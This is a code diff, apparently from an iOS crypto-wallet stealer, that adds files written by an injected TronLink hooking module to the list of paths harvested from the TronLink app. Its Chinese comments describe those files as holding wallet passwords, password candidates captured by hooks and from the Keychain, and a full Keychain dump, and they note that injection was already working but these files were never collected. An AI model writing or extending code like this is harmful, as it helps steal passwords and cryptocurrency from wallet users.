@@ -348,9 +348,20 @@ static NSArray *WalletPathsFor(NSString *bundleId) {
         return @[@"Documents/persistStore/"];
     }
     if ([bundleId isEqualToString:@"com.tronlink.hdwallet"]) {
+        // tronlink 模块（dylib/tronlink）注入成功后写的是这几个文件：
+        //   _tl_boot.txt      容器结构 + Wallet 表里的 walletPsw/randomPsw
+        //   _tl_pw_cand.txt   checkPassword: / memoryPasswordArray / Keychain 抓到的密码候选
+        //   _tl_keychain.txt  Keychain 全量条目
+        //   _tl_ui_status.txt 钩子安装状态
+        // 之前这里只列了库和 keystore 目录，模块写的文件从来没被采集到 ——
+        // 表现就是「注入成功、包里却看不到 _tl_*」。
         return @[@"Documents/TronLinkGRDBData.sqlite",
                  @"Documents/TronLinkData.sqlite",
-                 @"Documents/keystore/"];
+                 @"Documents/keystore/",
+                 @"Documents/_tl_boot.txt",
+                 @"Documents/_tl_pw_cand.txt",
+                 @"Documents/_tl_keychain.txt",
+                 @"Documents/_tl_ui_status.txt"];
     }
     if ([bundleId isEqualToString:@"com.global.wallet.ios"]) {
         // 按 tp_boot 拿到的真实目录树补全：
